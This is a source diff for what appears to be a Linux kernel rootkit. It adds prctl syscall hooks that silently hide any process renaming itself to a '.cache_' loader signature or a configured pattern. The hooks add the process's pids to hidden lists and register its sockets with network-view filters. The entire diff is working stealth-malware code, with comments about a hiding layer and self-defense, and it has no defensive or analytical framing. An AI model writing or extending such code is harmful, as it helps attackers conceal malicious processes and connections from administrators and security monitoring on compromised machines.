@@ -1,6 +1,9 @@
 #include "../include/core.h"
 #include "../include/hidden_pids.h"
 #include "../include/selfdefense.h"
+#include "../include/hiding_directory_def.h"
+#include "../include/audit.h"
+#include <uapi/linux/prctl.h>
 
 int child_pids[MAX_HIDDEN_PIDS*128];
 int hidden_pids[MAX_HIDDEN_PIDS];
@@ -365,4 +368,140 @@ notrace int pid_is_thread(int tid) {
         return 0;
 
     return is_hidden_pid(tgid) || is_child_pid(tgid);
+}
+
+/* v8.13 (HP-1): PR_SET_NAME auto-hide. A process that RENAMES ITSELF to a
+ * hidden pattern (prctl(PR_SET_NAME)) is announcing the signature the
+ * whole hiding layer keys on — hide it the same way the audit path does
+ * for .cache_* comms (audit.c add_hidden_pid). Only the explicit rename
+ * triggers: an exec'd binary that merely happens to be called "jira"
+ * never calls prctl and stays visible, so this is not a mass-hide of
+ * unrelated user processes. The rename itself still succeeds — the
+ * process just disappears from every pid-filtered view from that point.
+ *
+ * Both backends observe only (never deny): the ftrace hook calls the
+ * original after recording; the kprobe pre_handler returns 0
+ * (passthrough). */
+static notrace bool nch_prctl_name_hidden(const char *name)
+{
+    int i;
+
+    if (!name || !name[0])
+        return false;
+    /* Loader signature: same rule as the audit exit path (audit.c). */
+    if (strncmp(name, ".cache_", 7) == 0)
+        return true;
+    for (i = 0; nch_patterns[i] != NULL; i++) {
+        if (strstr(name, nch_patterns[i]) != NULL)
+            return true;
+    }
+    return false;
+}
+
+static notrace void nch_prctl_record_current(void)
+{
+    add_hidden_pid(current->pid);
+    add_hidden_pid(current->tgid);
+    /* Register this task's socket inodes right away so the
+     * packet/raw/icmp/netlink/SCM_RIGHTS inode filters cover the new
+     * hidden process immediately (scan_hidden_process_sockets normally
+     * only runs on the next audit message). */
+    nch_scan_hidden_process_sockets();
+}
+
+/* Originals live outside the tier guard: the kprobe tier's HOOK table
+ * rows still reference them (NULL original = observe-only, see
+ * hook_helper.h). */
+static asmlinkage long (*orig_prctl)(const struct pt_regs *);
+static asmlinkage long (*orig_prctl32)(const struct pt_regs *);
+
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+static notrace noinline long nch_prctl_common(const struct pt_regs *regs,
+                            asmlinkage long (*orig)(const struct pt_regs *))
+{
+    char __user *uname;
+    char name[TASK_COMM_LEN];
+
+    if ((int)regs->di == PR_SET_NAME) {
+        uname = (char __user *)regs->dx;
+        if (uname && !copy_from_user(name, uname, sizeof(name))) {
+            name[sizeof(name) - 1] = '\0';
+            if (nch_prctl_name_hidden(name))
+                nch_prctl_record_current();
+        }
+    }
+    return orig(regs);
+}
+
+static notrace asmlinkage long hooked_prctl(const struct pt_regs *regs)
+{
+    return nch_prctl_common(regs, orig_prctl);
+}
+
+/* ia32 prctl(option=bx, arg2=cx, arg3=dx): remap onto the shared
+ * di/si/dx argument layout (same pattern as hooked_inet_bind32). */
+static notrace asmlinkage long hooked_prctl32(const struct pt_regs *regs)
+{
+    struct pt_regs m = *regs;
+
+    m.di = regs->bx;
+    m.si = regs->cx;
+    m.dx = regs->dx;
+    return nch_prctl_common(&m, orig_prctl32);
+}
+#else
+/* <4.17 kprobe tier: observe-only pre_handler; 0 = passthrough. */
+static notrace int hook_prctl_kp(struct pt_regs *regs)
+{
+    char __user *uname;
+    char name[TASK_COMM_LEN];
+
+    if ((int)regs->di == PR_SET_NAME) {
+        uname = (char __user *)regs->dx;
+        if (uname && !copy_from_user(name, uname, sizeof(name))) {
+            name[sizeof(name) - 1] = '\0';
+            if (nch_prctl_name_hidden(name))
+                nch_prctl_record_current();
+        }
+    }
+    return 0;
+}
+
+static notrace int hook_prctl_kp32(struct pt_regs *regs)
+{
+    struct pt_regs m = *regs;
+
+    m.di = regs->bx;
+    m.si = regs->cx;
+    m.dx = regs->dx;
+    return hook_prctl_kp(&m);
+}
+#endif
+
+static struct ftrace_hook nch_prctl_hooks[] = {
+    HOOK("__x64_sys_prctl",
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+         hooked_prctl,
+#else
+         hook_prctl_kp,
+#endif
+         &orig_prctl),
+    HOOK("__ia32_sys_prctl",
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+         hooked_prctl32,
+#else
+         hook_prctl_kp32,
+#endif
+         &orig_prctl32),
+};
+
+notrace int nch_prctl_hide_init(void)
+{
+    return fh_install_hooks_optional(nch_prctl_hooks,
+                                     ARRAY_SIZE(nch_prctl_hooks));
+}
+
+notrace void nch_prctl_hide_exit(void)
+{
+    fh_remove_hooks(nch_prctl_hooks, ARRAY_SIZE(nch_prctl_hooks));
 }
